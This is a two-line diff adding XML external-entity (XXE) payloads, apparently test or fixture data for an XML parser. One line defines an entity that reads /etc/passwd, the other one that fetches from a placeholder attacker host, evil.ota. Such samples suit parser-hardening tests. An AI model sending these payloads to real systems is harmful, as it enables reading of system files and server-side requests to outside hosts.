@@ -1,0 +1,2 @@
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "http://evil.ota/x">]><r>&x;</r>
